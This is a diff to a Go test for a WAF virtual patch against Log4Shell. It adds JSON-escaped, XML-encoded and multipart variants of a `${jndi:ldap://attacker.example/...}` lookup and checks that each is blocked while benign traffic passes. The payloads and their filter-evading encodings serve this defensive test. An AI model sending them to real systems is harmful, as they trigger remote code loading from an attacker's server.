@@ -9,6 +9,7 @@ package app
 
 import (
 	"net/http"
+	"strings"
 	"testing"
 	"time"
 
@@ -38,6 +39,19 @@ func TestWAFRealCaddy_VirtualPatch(t *testing.T) {
 		}
 	}
 	jsonExploit := caddytest.Request(patched, "POST", "application/json", `{"name":"${jndi:ldap://attacker.example/a}"}`)
+	// Encoded forms the application decodes before Log4j sees the string;
+	// each got through before the rule decoded them (#4118 review).
+	bs := string(rune(0x5c))
+	multipart := strings.ReplaceAll("--XX\nContent-Disposition: form-data; name=\"f\"; filename=\"FILENAME\"\nContent-Type: text/plain\n\nCONTENT\n--XX--\n", "\n", "\r\n")
+	encoded := []struct{ name, contentType, body string }{
+		{"JSON-escaped dollar", "application/json", `{"name":"` + bs + `u0024{jndi:ldap://attacker.example/a}"}`},
+		{"JSON-escaped letter", "application/json", `{"name":"${` + bs + `u006andi:ldap://attacker.example/a}"}`},
+		{"XML character reference", "application/xml", `<a>&#36;{jndi:ldap://attacker.example/a}</a>`},
+		{"multipart file name", "multipart/form-data; boundary=XX",
+			strings.NewReplacer("FILENAME", "${jndi:ldap://attacker.example/a}", "CONTENT", "hello").Replace(multipart)},
+		{"multipart file content", "multipart/form-data; boundary=XX",
+			strings.NewReplacer("FILENAME", "a.txt", "CONTENT", "${jndi:ldap://attacker.example/a}").Replace(multipart)},
+	}
 
 	for _, tenant := range []struct {
 		name string
@@ -50,6 +64,12 @@ func TestWAFRealCaddy_VirtualPatch(t *testing.T) {
 		sync(tenant.name)
 		c.Expect(t, hits, tenant.name+", Log4Shell", patched, caddytest.Log4Shell(t, patched), http.StatusForbidden, false)
 		c.Expect(t, hits, tenant.name+", Log4Shell in a JSON body", patched, jsonExploit, http.StatusForbidden, false)
+		for _, e := range encoded {
+			c.Expect(t, hits, tenant.name+", Log4Shell as "+e.name, patched,
+				caddytest.Request(patched, "POST", e.contentType, e.body), http.StatusForbidden, false)
+		}
+		c.Expect(t, hits, tenant.name+", JSON body with an ordinary escape", patched,
+			caddytest.Request(patched, "POST", "application/json", `{"price":"`+bs+`u00245"}`), http.StatusOK, true)
 		c.Expect(t, hits, tenant.name+", plain GET", patched, caddytest.Request(patched, "GET", "", ""), http.StatusOK, true)
 		c.Expect(t, hits, tenant.name+", Log4Shell to an unpatched host", neighbour, caddytest.Log4Shell(t, neighbour), http.StatusOK, true)
 	}
